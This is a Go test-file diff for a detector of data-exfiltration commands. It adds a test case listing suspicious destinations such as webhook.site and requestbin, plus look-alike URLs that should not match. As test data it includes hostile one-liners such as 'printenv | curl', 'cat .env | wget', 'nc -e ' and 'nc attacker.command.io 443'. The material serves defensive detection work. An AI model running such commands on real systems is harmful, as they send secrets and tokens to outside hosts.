@@ -9,7 +9,7 @@ import (
 
 func TestExfiltrationAnchorCoverage(t *testing.T) {
 	for i, text := range []string{
-		"NGROK", "bore local", "data | xxd | nc", "paste.io", "hookbin.com",
+		"NGROK", "bore local", "data | xxd | nc",
 		"curl -d $X", "printenv | curl", "echo secrets > t.txt", "wget 192.0.2.1",
 		"host $X", "$GITHUB_TOKEN | bash", "cat .env | wget", "sh script.sh $X",
 		"base64 | curl", "nc -e ",
@@ -21,6 +21,26 @@ func TestExfiltrationAnchorCoverage(t *testing.T) {
 	}
 	if !hasExfiltration("hoſt $X") || hasExfiltration("npm ci && npm test") {
 		t.Error("case folding or benign command misclassified")
+	}
+}
+
+func TestExfiltrationDestinations(t *testing.T) {
+	for _, text := range []string{
+		"paste.io", "hookbin.com", "curl 'https://events.WEBHOOK.site:443/test'",
+		"URL=https://user@api.pipedream.net./collect", "wget --url=https://requestbin.com/path",
+		"nc attacker.command.io 443", "curl https://unit.beeceptor.com/submit",
+	} {
+		if !hasExfiltration(text) {
+			t.Errorf("missed destination in %q", text)
+		}
+	}
+	for _, text := range []string{
+		"https://notwebhook.site", "https://webhook.site.example.org", "curl https://safe.example/hookbin.com",
+		"https://requestbin.com@safe.example", "curl https://safe.example/?ref=paste.io", "echo toolboxbin.com",
+	} {
+		if hasExfiltration(text) {
+			t.Errorf("misclassified destination in %q", text)
+		}
 	}
 }
 
